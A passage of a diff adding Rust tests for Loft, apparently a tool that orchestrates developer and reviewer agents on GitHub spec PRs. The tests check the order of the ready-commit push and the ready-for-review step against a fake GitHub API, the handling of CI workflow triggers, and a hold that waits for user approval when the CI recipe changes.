+
+    fn pr_500(head: &str, draft: bool) -> Value {
+        json!({ "number": 500, "node_id": "PR_500", "state": "open", "draft": draft, "head": { "ref": "spec/40-rounds", "sha": head }, "base": { "ref": "main" } })
+    }
+
+    /// What Loft asked GitHub to make the PR ready, in order: `commit` (the ready commit made), `push` (the branch moved
+    /// to it) and `ready` (the PR marked ready for review).
+    fn ready_calls(fake: &Fake, slug: &str) -> Vec<&'static str> {
+        fake.seen("/")
+            .into_iter()
+            .filter_map(|s| match (s.method.as_str(), s.path.as_str()) {
+                ("POST", p) if p == format!("/repos/{slug}/git/commits") => Some("commit"),
+                ("PATCH", p) if p == format!("/repos/{slug}/git/refs/heads/spec/40-rounds") => Some("push"),
+                ("POST", "/graphql") if s.body["query"].as_str().is_some_and(|q| q.contains("markPullRequestReadyForReview")) => Some("ready"),
+                ("POST", "/graphql") => Some("other graphql"),
+                _ => None,
+            })
+            .collect()
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn with_a_workflow_on_ready_for_review_the_ready_commit_is_pushed_before_the_pr_is_marked_ready() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-first";
+        ready_with_loft_ci(&st, &fake, slug, true);
+        workflow_on(&fake, slug, true, ON_READY);
+        assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+        // The PR still a draft, the push runs only the jobs that don't skip drafts; marking it ready then starts the
+        // `ready_for_review` run on the ready commit: one run, none cancelled.
+        assert_eq!(ready_calls(&fake, slug), ["commit", "push", "ready"]);
+        assert_eq!(fake.seen(&format!("/repos/{slug}/contents/.github/workflows?ref=spec/40-rounds")).len(), 1, "read at the branch's tip");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_ci_fix.as_str()), ("ready", "following", READY_COMMIT));
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn without_a_workflow_on_ready_for_review_the_pr_is_marked_ready_before_the_ready_commit_is_pushed() {
+        // `ready_for_review` nowhere, or only on a PR into another base: today's order, so the jobs that skip drafts run
+        // on the ready commit.
+        let into_release = ON_READY.replace("  pull_request:\n", "  pull_request:\n    branches: [release]\n");
+        for (n, ci) in ["on:\n  pull_request:\njobs:\n  test:\n    runs-on: ubuntu-latest\n", "on: [push, pull_request]\njobs:\n  test:\n    runs-on: ubuntu-latest\n", &into_release].into_iter().enumerate() {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-after-{n}");
+            ready_with_loft_ci(&st, &fake, slug, true);
+            workflow_on(&fake, slug, true, ci);
+            assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+            assert_eq!(ready_calls(&fake, slug), ["ready", "commit", "push"], "{ci}");
+            assert_eq!(fake.seen(&format!("/repos/{slug}/contents/.github/workflows/ci.yml")).len(), 1, "read");
+            assert_eq!(delivery(&st, slug).final_ci_fix, READY_COMMIT);
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn workflows_loft_cant_read_keep_todays_order() {
+        for listing in [500, 403] {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-unread-{listing}");
+            ready_with_loft_ci(&st, &fake, slug, true);
+            workflow_on(&fake, slug, true, ON_READY);
+            fake.route("GET", &format!("/repos/{slug}/contents/.github/workflows"), listing, json!({ "message": "Server Error" }));
+            assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+            assert_eq!(fake.seen(&format!("/repos/{slug}/contents/.github/workflows?")).len(), 1, "asked");
+            assert_eq!(ready_calls(&fake, slug), ["ready", "commit", "push"]);
+        }
+        // A workflow file GitHub won't give: unread too.
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-unread-file";
+        ready_with_loft_ci(&st, &fake, slug, true);
+        workflow_on(&fake, slug, true, ON_READY);
+        fake.route("GET", &format!("/repos/{slug}/contents/.github/workflows/ci.yml"), 502, json!({ "message": "Bad Gateway" }));
+        assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+        assert_eq!(ready_calls(&fake, slug), ["ready", "commit", "push"]);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_spec_pr_already_ready_gets_its_ready_commit_as_today_and_never_goes_back_to_draft() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-already";
+        ready_with_loft_ci(&st, &fake, slug, false);
+        workflow_on(&fake, slug, true, ON_READY);
+        assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+        // No GraphQL at all: neither marked ready again nor turned back into a draft to push first.
+        assert_eq!(ready_calls(&fake, slug), ["commit", "push"]);
+        assert!(fake.seen("/graphql").is_empty());
+        assert!(fake.seen(&format!("/repos/{slug}/contents/.github/workflows")).is_empty(), "no order to choose");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci_fix.as_str()), ("ready", READY_COMMIT));
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_public_repos_workflows_are_read_too_and_choose_the_order_alike() {
+        for (n, ci, order) in [(0, ON_READY, ["commit", "push", "ready"]), (1, "on: [pull_request]\njobs:\n  test:\n    runs-on: ubuntu-latest\n", ["ready", "commit", "push"])] {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-public-{n}");
+            ready_with_loft_ci(&st, &fake, slug, true);
+            workflow_on(&fake, slug, false, ci);
+            assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+            assert_eq!(fake.seen(&format!("/repos/{slug}/contents/.github/workflows/ci.yml?ref=spec/40-rounds")).len(), 1, "read though public");
+            assert_eq!(ready_calls(&fake, slug), order, "{ci}");
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_safety_net_leaves_the_runs_of_a_ready_commit_pushed_on_the_draft_alone_and_a_retry_reuses_it() {
+        use crate::skip_checks::tests::run;
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-net";
+        ready_with_loft_ci(&st, &fake, slug, true);
+        workflow_on(&fake, slug, true, ON_READY);
+        // Pushed first, then GitHub refuses to mark the PR ready: the Delivery is still in work, its commits still marked.
+        fake.route("POST", "/graphql", 200, json!({ "errors": [{ "message": "Something went wrong" }] }));
+        assert!(ready_if_done(&st, &delivery(&st, slug)).await.unwrap_err().contains("couldn't mark spec PR #500 ready for review: Something went wrong"));
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_ci_fix.as_str(), d.ready_retry), ("final_review", "", READY_COMMIT, true));
+        assert!(crate::skip_checks::marks(&st, &d).await);
+        // The ready commit's runs on the draft (its push, the PR's `synchronize`) stay; a leaked commit's are cancelled.
+        let runs = json!({ "workflow_runs": [
+            run(951, "in_progress", "push", "spec/40-rounds", READY_COMMIT),
+            run(952, "queued", "pull_request", "spec/40-rounds", READY_COMMIT),
+            run(953, "in_progress", "push", "spec/40-rounds", "aaa1111"),
+        ] });
+        fake.route("GET", &format!("/repos/{slug}/actions/runs?branch=spec/40-rounds&per_page=50"), 200, runs);
+        fake.route("POST", &format!("/repos/{slug}/actions/runs/953/cancel"), 202, json!({}));
+        crate::skip_checks::follow(&st).await;
+        assert_eq!(cancelled(&fake, slug), [format!("/repos/{slug}/actions/runs/953/cancel")]);
+
+        // The retry finds the ready commit at the head: it marks the PR ready, with no second empty commit.
+        pr_500_at(&fake, slug, READY_COMMIT, true);
+        fake.route("POST", "/graphql", 200, json!({ "data": { "markPullRequestReadyForReview": { "pullRequest": { "isDraft": false } } } }));
+        assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+        assert_eq!(ready_calls(&fake, slug), ["commit", "push", "ready", "ready"]);
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_ci_fix.as_str(), d.ready_retry), ("ready", "following", READY_COMMIT, false));
+    }
+
+    /// The `pull_request` runs of `ci.yml` GitHub lists on the ready commit: `(id, status)` each.
+    fn ready_commit_runs(fake: &Fake, slug: &str, runs: &[(i64, &str)]) {
+        let runs: Vec<Value> = runs.iter().map(|(id, status)| json!({ "id": id, "path": ".github/workflows/ci.yml", "event": "pull_request", "status": status, "head_sha": READY_COMMIT })).collect();
+        fake.route("GET", &format!("/repos/{slug}/actions/runs?head_sha={READY_COMMIT}&per_page=100"), 200, json!({ "workflow_runs": runs }));
+    }
+
+    /// The ready commit's checks and commit statuses, in a repo with an active workflow.
+    fn ready_commit_checks(fake: &Fake, slug: &str, runs: Value) {
+        fake.route("GET", &format!("/repos/{slug}/commits/{READY_COMMIT}/check-runs"), 200, json!({ "check_runs": runs }));
+        fake.route("GET", &format!("/repos/{slug}/commits/{READY_COMMIT}/status"), 200, json!({ "statuses": [] }));
+        fake.route("GET", &format!("/repos/{slug}/actions/workflows"), 200, json!({ "workflows": [{ "id": 1, "state": "active" }] }));
+    }
+
+    /// `slug`'s ready commit, pushed on the draft, whose run there (run 1) skipped `test` and passed `lint`: the PR
+    /// marked ready at the first try, or, on a `retry`, once GitHub refused it.
+    async fn ready_on_the_drafts_checks(st: &AppState, fake: &Fake, slug: &str, retry: bool) {
+        ready_with_loft_ci(st, fake, slug, true);
+        workflow_on(fake, slug, true, ON_READY);
+        ready_commit_checks(fake, slug, json!([ci_job(77, "test", 1, "skipped"), ci_job(78, "lint", 1, "success")]));
+        ready_commit_runs(fake, slug, &[(1, "completed")]);
+        if retry {
+            fake.route("POST", "/graphql", 200, json!({ "errors": [{ "message": "Something went wrong" }] }));
+            assert!(ready_if_done(st, &delivery(st, slug)).await.is_err());
+            pr_500_at(fake, slug, READY_COMMIT, true);
+            fake.route("POST", "/graphql", 200, json!({ "data": { "markPullRequestReadyForReview": { "pullRequest": { "isDraft": false } } } }));
+        } else {
+            // Read as a draft at the old head, then at the ready commit, and then ready.
+            fake.in_turn("GET", &format!("/repos/{slug}/pulls/500"), vec![(200, pr_500(CI_HEAD, true)), (200, pr_500(READY_COMMIT, true)), (200, pr_500(READY_COMMIT, false))]);
+        }
+        assert_eq!(ready_if_done(st, &delivery(st, slug)).await, Ok(Some(500)));
+        pr_500_at(fake, slug, READY_COMMIT, false);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_drafts_checks_on_the_ready_commit_never_end_the_delivery_which_waits_for_the_run_marking_it_ready_starts() {
+        for retry in [false, true] {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-draft-checks-{retry}");
+            ready_on_the_drafts_checks(&st, &fake, slug, retry).await;
+            let waits = |why: &str| {
+                let d = delivery(&st, slug);
+                assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.done_at.as_str()), ("ready", "following", ""), "retry {retry}: {why}");
+            };
+            waits("as the PR is marked ready");
+            crate::delivery::follow_all(&st).await;
+            waits("only the draft's run");
+            // GitHub lists no run yet, though the draft's checks are there.
+            ready_commit_runs(&fake, slug, &[]);
+            crate::delivery::follow_all(&st).await;
+            waits("no run listed");
+            // The `ready_for_review` run started, with no check run of its own yet.
+            ready_commit_runs(&fake, slug, &[(2, "queued"), (1, "completed")]);
+            crate::delivery::follow_all(&st).await;
+            waits("its run has no check runs yet");
+            ready_commit_runs(&fake, slug, &[(2, "completed"), (1, "completed")]);
+            ready_commit_checks(&fake, slug, json!([ci_job(77, "test", 1, "skipped"), ci_job(78, "lint", 1, "success"), ci_job(79, "test", 2, "success"), ci_job(80, "lint", 2, "success")]));
+            crate::delivery::follow_all(&st).await;
+            let d = delivery(&st, slug);
+            assert!(!d.done_at.is_empty() && d.final_no_ci.is_empty(), "retry {retry}: {d:?}");
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ready_commit_whose_ready_run_fails_opens_a_final_round_and_one_with_no_ready_run_ends_past_the_grace_saying_so() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-run-red";
+        ready_on_the_drafts_checks(&st, &fake, slug, false).await;
+        ready_commit_runs(&fake, slug, &[(2, "completed"), (1, "completed")]);
+        ready_commit_checks(&fake, slug, json!([ci_job(77, "test", 1, "skipped"), ci_job(79, "test", 2, "failure")]));
+        failed_in(&fake, slug, 79, "Run cargo test");
+        fake.route("GET", &format!("/repos/{slug}/actions/jobs/79/logs"), 200, json!("thread 'store::total' panicked"));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert!(d.done_at.is_empty() && d.final_rounds == 1, "{d:?}");
+
+        // The run never shows up: past the grace the Delivery is done, and the PR says no CI ran once it was ready.
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-run-missing";
+        ready_on_the_drafts_checks(&st, &fake, slug, false).await;
+        fake.route("POST", &format!("/repos/{slug}/issues/500/comments"), 201, json!({ "id": 1 }));
+        let ago = (chrono::Utc::now() - chrono::Duration::minutes(31)).to_rfc3339();
+        crate::delivery::update(&st, slug, 40, |d| (d.final_ci_since, d.ci_head_seen) = (ago.clone(), ago.clone()));
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.done_at.is_empty(), d.final_no_ci.as_str()), (false, &READY_COMMIT[..7]));
+        let said = posts(&fake, slug, "issues/500/comments");
+        assert!(said.iter().any(|c| c["body"].as_str().unwrap_or_default().contains("Its checks are from while the PR was a draft")), "{said:?}");
+    }
+
+    /// How many times Loft listed the ready commit's runs before it marked the PR ready.
+    fn looks_before_ready(fake: &Fake) -> usize {
+        fake.seen("/").iter().take_while(|s| s.path != "/graphql").filter(|s| s.path.contains(&format!("head_sha={READY_COMMIT}"))).count()
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_pr_github_hasnt_moved_to_the_ready_commit_isnt_marked_ready_until_a_later_poll_finds_it_there() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-head-late";
+        ready_with_loft_ci(&st, &fake, slug, true);
+        workflow_on(&fake, slug, true, ON_READY);
+        ready_commit_runs(&fake, slug, &[]);
+        fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": READY_COMMIT } }));
+        // The branch moved, the PR's head didn't: marked ready now, its `ready_for_review` run would be on the old head.
+        // Nor on the next poll, which finds the ready commit on the branch and makes no second one.
+        pr_500_at(&fake, slug, CI_HEAD, true);
+        for _ in 0..2 {
+            let e = ready_if_done(&st, &delivery(&st, slug)).await.unwrap_err();
+            assert!(e.contains("GitHub hasn't moved it to the pushed commit `4ead4ea` yet"), "{e}");
+            assert_eq!(ready_calls(&fake, slug), ["commit", "push"]);
+            let d = delivery(&st, slug);
+            assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_ci_fix.as_str(), d.ready_retry), ("final_review", "", READY_COMMIT, true));
+        }
+        // The head moved, and the push's run is listed a moment later: the retry waits for it too.
+        pr_500_at(&fake, slug, READY_COMMIT, true);
+        let run = json!({ "id": 1, "path": ".github/workflows/ci.yml", "event": "pull_request", "status": "in_progress", "head_sha": READY_COMMIT });
+        fake.in_turn("GET", &format!("/repos/{slug}/actions/runs?head_sha={READY_COMMIT}&per_page=100"), vec![(200, json!({ "workflow_runs": [] })), (200, json!({ "workflow_runs": [run] }))]);
+        assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+        assert_eq!(ready_calls(&fake, slug), ["commit", "push", "ready"]);
+        assert_eq!(looks_before_ready(&fake), 2);
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.final_ci.as_str(), d.final_ci_fix.as_str(), d.ready_retry), ("ready", "following", READY_COMMIT, false));
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_pr_is_marked_ready_once_the_pushs_run_is_listed_or_after_a_short_wait_when_none_ever_is() {
+        let only_ready = ON_READY.replace("opened, synchronize, reopened, ", "");
+        // The run listed at the third look; never (a `paths` filter); and a workflow the push doesn't start: none to wait for.
+        for (n, ci, listed, looks) in [(0, ON_READY, true, 3), (1, ON_READY, false, crate::delivery::PUSH_LOOKS), (2, only_ready.as_str(), false, 0)] {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-run-late-{n}");
+            ready_with_loft_ci(&st, &fake, slug, true);
+            workflow_on(&fake, slug, true, ci);
+            let run = json!({ "id": 1, "path": ".github/workflows/ci.yml@refs/pull/500/merge", "event": "pull_request", "status": "queued", "head_sha": READY_COMMIT });
+            // A run of another event isn't the push's on the PR.
+            let push = json!({ "id": 3, "path": ".github/workflows/ci.yml", "event": "push", "status": "queued", "head_sha": READY_COMMIT });
+            let none = (200, json!({ "workflow_runs": [push] }));
+            let last = if listed { (200, json!({ "workflow_runs": [run] })) } else { none.clone() };
+            fake.in_turn("GET", &format!("/repos/{slug}/actions/runs?head_sha={READY_COMMIT}&per_page=100"), vec![none.clone(), none, last]);
+            assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)), "{n}");
+            assert_eq!((ready_calls(&fake, slug), looks_before_ready(&fake)), (vec!["commit", "push", "ready"], looks), "{n}");
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_second_workflow_that_skips_drafts_without_ready_for_review_keeps_todays_order() {
+        use base64::Engine;
+        let e2e = "on: pull_request\njobs:\n  e2e:\n    if: github.event.pull_request.draft == false\n    runs-on: ubuntu-latest\n";
+        let needs = "on: pull_request\njobs:\n  gate:\n    if: ${{ !github.event.pull_request.draft }}\n    runs-on: ubuntu-latest\n  e2e:\n    needs: gate\n    runs-on: ubuntu-latest\n";
+        let (first, today) = (["commit", "push", "ready"], ["ready", "commit", "push"]);
+        for (n, second, order) in [
+            (0, e2e.to_string(), today),
+            (1, needs.to_string(), today),
+            // It lists `ready_for_review` too, skips no draft, or doesn't run on this PR's pushes: nothing is lost.
+            (2, ON_READY.to_string(), first),
+            (3, "on: pull_request\njobs:\n  lint:\n    runs-on: ubuntu-latest\n".to_string(), first),
+            (4, e2e.replace("on: pull_request\n", "on:\n  pull_request:\n    branches: [release]\n"), first),
+            (5, e2e.replace("on: pull_request\n", "on:\n  pull_request:\n    types: [opened]\n"), first),
+        ] {
+            let st = state();
+            let fake = own_fake(&st);
+            let slug = &format!("octo/ready-two-{n}");
+            ready_with_loft_ci(&st, &fake, slug, true);
+            workflow_on(&fake, slug, true, ON_READY);
+            let file = |name: &str| json!({ "type": "file", "name": name, "path": format!(".github/workflows/{name}") });
+            fake.route("GET", &format!("/repos/{slug}/contents/.github/workflows"), 200, json!([file("ci.yml"), file("e2e.yml")]));
+            fake.route("GET", &format!("/repos/{slug}/contents/.github/workflows/e2e.yml"), 200, json!({ "encoding": "base64", "content": base64::engine::general_purpose::STANDARD.encode(&second) }));
+            assert_eq!(ready_if_done(&st, &delivery(&st, slug)).await, Ok(Some(500)));
+            assert_eq!(ready_calls(&fake, slug), order, "{second}");
+            assert_eq!(delivery(&st, slug).ready_runs.is_some(), order == first, "{second}");
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_project_without_a_ci_recipe_waits_for_its_ci_on_github_as_before_and_gets_no_checkout() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-none", "octo/lci-none");
+        let (dev, _team) = building(&st, &fake, name, &["qa"]).await;
+        // Its own repo, with no recipe on `main`: Loft reads it and keeps nothing.
+        let repo = crate::loft_ci::tests::Repo::origin_of(&st, name);
+        crate::loft_ci::tests::sh(&repo.work, &["checkout", "-q", "-b", "spec/40-rounds"]);
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        let out = tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert!(out.contains("qa agent (QA) are reviewing it, and Loft follows its CI. Loft wakes you if they ask for changes or the CI fails, and closes it when they pass and the CI is green."), "{out}");
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_eq!((t.verdicts.get("ci").map(String::as_str), t.verdicts.get("loft_ci"), t.loft_ci.as_str()), (Some("pending"), None, ""));
+        assert!(!crate::loft_ci::checkout_dir(&st, name).exists());
+        assert!(st.db.ci_runs_in(&["queued", "running", "passed", "failed", "error"]).unwrap().is_empty(), "no CI run recorded");
+        // And a project whose folder's `origin` is on GitHub asks GitHub, which has no recipe either: as before too.
+        let (fake, st) = (fake_github(), state());
+        let (dev, _team) = building(&st, &fake, "lci-github", &["qa"]).await;
+        tool(&st, &dev, "submit_ticket", submit_41()).await.unwrap();
+        assert!(fake.seen("/repos/octo/lci-github/contents/loft-ci.toml").len() > 0, "GitHub was asked");
+        assert_eq!(delivery(&st, "octo/lci-github").ticket(41).unwrap().verdicts.get("ci").map(String::as_str), Some("pending"));
+        assert!(!crate::loft_ci::checkout_dir(&st, "lci-github").exists());
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ci_run_loft_ci_cant_run_stalls_the_delivery_for_the_user_and_resume_asks_for_it_again() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-cant", "octo/lci-cant");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        spec_issue(&st, &fake, name, slug);
+        let repo = loft_ci_project(&st, &fake, name, "[[check]]\nname = \"test\"\nrun = \"true\"\ntimeout = \"ten minutes\"\n").await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        let out = tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert!(out.contains("Loft CI couldn't run the CI run of #41: loft-ci.toml on `main` isn't a valid CI recipe"), "{out}");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str(), d.stalled_on.as_slice()), ("stalled", "loft_ci", &[41][..]));
+        let items = stalled_items(&st);
+        assert!(items[0]["reason"].as_str().unwrap().starts_with("Loft CI couldn't run the CI run of #41: loft-ci.toml on `main` isn't a valid CI recipe"), "{}", items[0]);
+        assert!(items[0]["text"].as_str().unwrap().contains("Stopped at: the CI run of #41 (loft-ci.toml on `main` isn't a valid CI recipe"), "{}", items[0]);
+        // The QA's pass doesn't end the stall: only Resume does.
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert_eq!(delivery(&st, slug).state, "stalled");
+
+        // The user fixes the recipe on `main` and resumes: Loft asks for the CI run again, and it closes on green.
+        crate::loft_ci::tests::sh(&repo.work, &["checkout", "-q", "main"]);
+        repo.commit(&[(crate::loft_ci::RECIPE_FILE, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")]))], "Fix the recipe");
+        let line = crate::delivery::resume(&st, slug, 40).await.unwrap();
+        assert!(line.contains(&format!("Loft CI runs the checks of #41 again, on `{}`.", &sha[..7])), "{line}");
+        assert_eq!(delivery(&st, slug).state, "running");
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn when_loft_cant_tell_whether_a_project_has_loft_ci_the_ticket_waits_for_resume_rather_than_closing_without_a_ci_run() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-unsure", "octo/lci-unsure");
+        let (dev, _) = building(&st, &fake, name, &[]).await;
+        spec_issue(&st, &fake, name, slug);
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        // Loft just started, and can't reach the repo: it can't tell whether the project has a recipe.
+        let folder = st.settings.boot().projects_dir.join(name);
+        let origin = crate::loft_ci::tests::sh(&folder, &["remote", "get-url", "origin"]);
+        crate::loft_ci::tests::sh(&folder, &["remote", "set-url", "origin", "/nowhere/lci-unsure.git"]);
+        crate::loft_ci::tests::forget_on(&st);
+        let out = tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert!(out.contains("Loft CI couldn't run the CI run of #41: Loft couldn't tell whether project lci-unsure has Loft CI: "), "{out}");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str(), standing(&st, slug, 41).0.as_str()), ("stalled", "loft_ci", "review"), "not closed without its CI run");
+
+        // Reachable again, Resume asks for the CI run, and the ticket closes on green.
+        crate::loft_ci::tests::sh(&folder, &["remote", "set-url", "origin", &origin]);
+        let line = crate::delivery::resume(&st, slug, 40).await.unwrap();
+        assert!(line.contains("Loft CI runs the checks of #41 again"), "{line}");
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+
+        // Once Loft could tell, it goes by that while it can't.
+        crate::loft_ci::tests::sh(&folder, &["remote", "set-url", "origin", "/nowhere/lci-unsure.git"]);
+        assert_eq!(crate::loft_ci::is_on(&st, name).await, Ok(true));
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_change_round_that_clears_the_ci_run_loft_ci_couldnt_run_ends_its_stall() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-cant-round", "octo/lci-cant-round");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        spec_issue(&st, &fake, name, slug);
+        fake.route("POST", &format!("/repos/{slug}/issues/41/labels"), 200, json!([]));
+        let repo = loft_ci_project(&st, &fake, name, "[[check]]\nname = \"test\"\nrun = \"true\"\ntimeout = \"ten minutes\"\n").await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert_eq!(delivery(&st, slug).stall_reason, "loft_ci");
+
+        // The QA asks for changes: the Dev's fix gets a CI run of its own, so the stall has no cause left.
+        let before = woken(&st, &dev).len();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "changes", "notes": "The total is off by one." })).await.unwrap();
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stalled_on.len(), d.ticket(41).unwrap().loft_ci_error.as_str()), ("running", 0, ""));
+        assert_eq!(woken(&st, &dev).len(), before + 1, "the Dev fixes it");
+        assert!(stalled_items(&st).is_empty());
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_change_to_the_ci_recipe_holds_the_spec_pr_from_going_ready_until_the_user_approves_it_or_the_dev_puts_it_back() {
+        let st = state();
+        let fake = own_fake(&st);
+        let (name, slug) = ("lci-hold", "octo/lci-hold");
+        let (dev, team) = building_both(&st, &fake, name, &["code_reviewer"]).await;
+        spec_issue(&st, &fake, name, slug);
+        let file = crate::loft_ci::RECIPE_FILE;
+        let base = crate::loft_ci::tests::recipe(&[], &[("lint", "true", "1m"), ("test", "true", "1m")]);
+        let repo = loft_ci_project(&st, &fake, name, &base).await;
+        let head = |sha: &str| fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": sha } }));
+        // The Dev drops a check from the recipe: its CI runs keep the base branch's, go green, and its tickets close.
+        let mine = crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")]);
+        let version = crate::loft_ci::recipe_version(&mine);
+        let ready_calls = || fake.seen("/graphql").len();
+        for (n, files) in [(41, vec![("store.rs", "work\n"), (file, mine.as_str())]), (42, vec![("api.rs", "work\n")])] {
+            let sha = delivered_with(&fake, slug, &repo, &files);
+            head(&sha);
+            tool(&st, &dev, "submit_ticket", json!({ "number": n, "commits": [sha] })).await.unwrap();
+            assert_eq!(ci_run_ended(&st, slug, n).await.commands.len(), 2, "the base branch's recipe");
+            crate::delivery::follow_all(&st).await;
+            assert_eq!(standing(&st, slug, n).0, "closed");
+        }
+        let d = delivery(&st, slug);
+        assert_eq!(d.state, "final_review");
+        let cr = &team[0];
+        let brief = woken(&st, cr).last().unwrap().clone();
+        assert!(brief.contains("- The branch changed `loft-ci.toml` (on `"), "the Code reviewer hears of it: {brief}");
+
+        // The Code reviewer passes: the spec PR stays a draft while the user hasn't decided, polls or not.
+        let calls = ready_calls();
+        let out = tool(&st, cr, "review_ticket", json!({ "number": 500, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert!(out.contains("` changes `loft-ci.toml`, and the user hasn't approved or refused that yet in Needs you. Loft marks it ready once they approve it."), "{out}");
+        assert!(out.contains("The spec PR #500 stays a draft: its last commit `"), "{out}");
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.ready_retry), ("final_review", true));
+        assert_eq!(recipe_items(&st).len(), 1, "still in Needs you");
+        crate::planning::retry_ready(&st, slug, true).await;
+        assert_eq!((delivery(&st, slug).state.as_str(), ready_calls()), ("final_review", calls));
+
+        // Refused: the Dev puts it back in final fixes.
+        let before = woken(&st, &dev).len();
+        decide(&st, slug, &version, false).await.unwrap();
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.ready_retry, ready_calls()), ("final_fixes", false, calls));
+        assert_eq!(woken(&st, &dev).len(), before + 1);
+        let brief = woken(&st, &dev).last().unwrap().clone();
+        assert!(brief.contains("can't be marked ready: its last commit `") && brief.contains("` changes `loft-ci.toml`, and the user refused it. Merged, the change would be the CI recipe of `main`."), "{brief}");
+        assert!(brief.contains("Put `loft-ci.toml` back as `main` has it") && brief.contains("call `mcp__loft__submit_ticket` with 500"), "{brief}");
+        assert!(brief.contains(&no_ci_wait("submit")), "{brief}");
+
+        // Back as `main` has it: the Code reviewer looks again, and its pass makes it ready.
+        let back = delivered_with(&fake, slug, &repo, &[(file, &base)]);
+        head(&back);
